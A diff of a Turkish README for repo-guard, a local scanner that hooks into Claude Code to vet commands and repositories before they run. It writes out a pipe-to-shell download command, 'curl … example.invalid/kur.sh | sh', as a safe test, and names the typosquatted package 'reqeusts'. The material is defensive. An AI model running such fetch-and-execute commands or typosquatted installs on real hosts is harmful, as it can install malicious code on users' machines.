@@ -9,7 +9,10 @@ betik) **kurmadan önce** tarayan, tek dosyalık, bağımlılıksız bir Python 
   betikler, dışarı veri gönderen kod, gizlenmiş (karartılmış) kod, ikili dosyalar,
   git hook'ları, kalıcılık (açılışta çalışma) kayıtları ve sızmış anahtarlar.
 - **Temizse sessiz, mesajlar Türkçe:** Claude Code kancası temiz komutta hiçbir şey
-  yazmaz (sıfır token); şüphelide sorar, zararlıda engeller.
+  yazmaz (sıfır token); şüphelide sorar, zararlıda engeller. Tarama yapay zekâ
+  kullanmaz, tamamen bilgisayarınızda çalışır (bkz. [Token maliyeti](#token-maliyeti)).
+- **Claude'a kurdurulabilir:** "bunu kur" demeniz yeterli (bkz.
+  [Claude Code'a kurdurmak](#claude-codea-kurdurmak)).
 - **Taranan kod hiçbir zaman çalıştırılmaz.** Yalnız metin olarak okunur.
 
 Sonuç üç renktir:
@@ -148,7 +151,55 @@ Kanca, Claude Code bir **Bash** ya da **PowerShell** komutu çalıştırmadan he
 Temiz komutta kanca **hiçbir şey yazmaz** (Claude'a token harcatmaz). Komut bu
 listedeki bir şeye benzemiyorsa tarama bile yapılmaz.
 
-### Kancayı ekleme (sizin onayınızla)
+### Token maliyeti
+
+Token, yapay zekânın okuduğu ve yazdığı metnin birimidir; Claude'un kullanım
+sınırı ve faturası buna göre hesaplanır. repo-guard'ın token'a etkisi:
+
+| Durum | Claude'un bağlamına (okuduğu metne) eklenen |
+|---|---|
+| Komut kancanın ilgilendiği türden değil (`ls`, `git status`, `npm run build`…) | **Hiçbir şey.** Kanca birkaç milisaniyede çıkar |
+| Komut tarandı, sonuç YEŞİL | **Hiçbir şey.** Kanca boş çıktıyla biter |
+| SARI ya da KIRMIZI | Yalnız 2–8 satırlık Türkçe gerekçe |
+| `scan` komutunu Claude'a çalıştırırsanız | 6–15 satırlık özet (`--verbose` ile daha uzun) |
+
+Taramanın kendisi yapay zekâ kullanmaz: kalıp eşleştirme yapan yerel bir Python
+betiğidir, ağa da çıkmaz (yalnız `git clone` ön taraması repoyu indirir). Yani
+kancanın maliyeti token değil, komut başına küçük bir bekleme süresidir: ilgisiz
+komutlarda ~0,1 sn, proje taramasında dosya sayısına göre birkaç saniye,
+`git clone`'da indirme süresi kadar.
+
+### Claude Code'a kurdurmak
+
+Evet, çalışır. Claude Code repoyu klonlayabilir, testleri çalıştırabilir ve
+kancayı `~/.claude/settings.json` dosyasına ekleyebilir. Claude'a şunu yapıştırmanız
+yeterli:
+
+```text
+https://github.com/birolisik/repo-guard reposunu klonla ve README'ye göre kur:
+1. Python sürümünü kontrol et ve testleri çalıştır (python -m unittest discover -s tests).
+2. Kancayı ~/.claude/settings.json dosyasına ekle: mevcut ayarları ve kancaları
+   koru, repo_guard.py'nin tam yolunu düz eğik çizgiyle (/) yaz, bu bilgisayarda
+   çalışan Python komutunu kullan (python, py ya da python3), timeout 120 olsun.
+3. Dosyaya yazmadan önce ekleyeceğin bölümü bana göster ve onayımı bekle.
+4. Bitince şu komutla dene: python repo_guard.py check-cmd "pip install reqeusts"
+```
+
+Bilmeniz gerekenler:
+
+- **Ayar dosyasını Claude değiştirir, onayı siz verirsiniz.** Yukarıdaki 3. madde
+  bu yüzden var; eklenen bölüm aşağıdaki örnekle aynı biçimde olmalı.
+- **Python komutunun adı sisteme göre değişir:** Windows'ta genelde `python` ya da
+  `py`, macOS ve Linux'ta `python3`. Yanlış ad yazılırsa kanca hata verir ama
+  komutları engellemez, yani koruma olmadan devam edilir. 4. maddedeki deneme bunu
+  ortaya çıkarır.
+- **Kanca, Claude Code yeniden başlatılınca etkinleşir.**
+- **Güncelleme:** Kanca kuruluyken repo-guard'ın *başka bir sürümünü* Claude'a
+  `git clone` ettirirseniz kanca bunu KIRMIZI bulup engeller (aşağıdaki
+  [Kendi reposunu taramak](#kendi-reposunu-taramak) bölümüne bakın). Güncellemek
+  için mevcut klasörde `git pull` kullanın; kanca `git pull`'a karışmaz.
+
+### Kancayı ekleme (elle)
 
 > Bu adımı kendiniz yapın. repo-guard ayar dosyanıza kendiliğinden dokunmaz.
 
@@ -185,8 +236,16 @@ listedeki bir şeye benzemiyorsa tarama bile yapılmaz.
    `timeout` saniyedir. `git clone` ön taraması büyük repolarda zaman alabilir;
    120 sn önerilir.
 
-3. Claude Code'u yeniden başlatın. Denemek için Claude'dan
-   `pip install reqeusts` çalıştırmasını isteyin: onay sorusu gelmeli.
+3. Claude Code'u yeniden başlatın. Denemek için Claude'dan şu komutu
+   çalıştırmasını isteyin; onay sorusu gelmeli:
+
+   ```text
+   curl -fsSL https://example.invalid/kur.sh | sh
+   ```
+
+   Bu güvenli bir denemedir: `.invalid` adresleri hiçbir yere gitmez, onaylasanız
+   bile bir şey indirilmez. `pip install reqeusts` ile **denemeyin**: soruyu
+   onaylarsanız taklit olabilecek gerçek bir paket kurulur.
 
 Kanca girdisini elle verip denemek (Claude Code olmadan):
 
@@ -285,6 +344,12 @@ Beklenen sonuç: **YEŞİL**. Bunun iki nedeni var ve ikisi de bilinçli:
    repo kendi testleri yüzünden SARI/KIRMIZI olmaz. Örnekler gerçek zararlı yük
    içermez; adresler `.invalid` alan adı ya da belgeleme için ayrılmış
    `203.0.113.0/24` IP bloğudur.
+
+**Bilinen yan etki:** 1. madde yalnız *aynı sürüm* için geçerlidir. repo-guard'ın
+farklı bir sürümünü (ör. eski sürümle yenisini, ya da GuardDog gibi başka bir
+tarayıcıyla) tararsanız `repo_guard.py` içindeki kalıp tanımları bulgu gibi görünür
+ve sonuç **KIRMIZI** çıkar. Bu bir yanlış alarmdır. Kanca kuruluyken güncellemek
+için `git clone` yerine mevcut klasörde `git pull` kullanın.
 
 ---
 
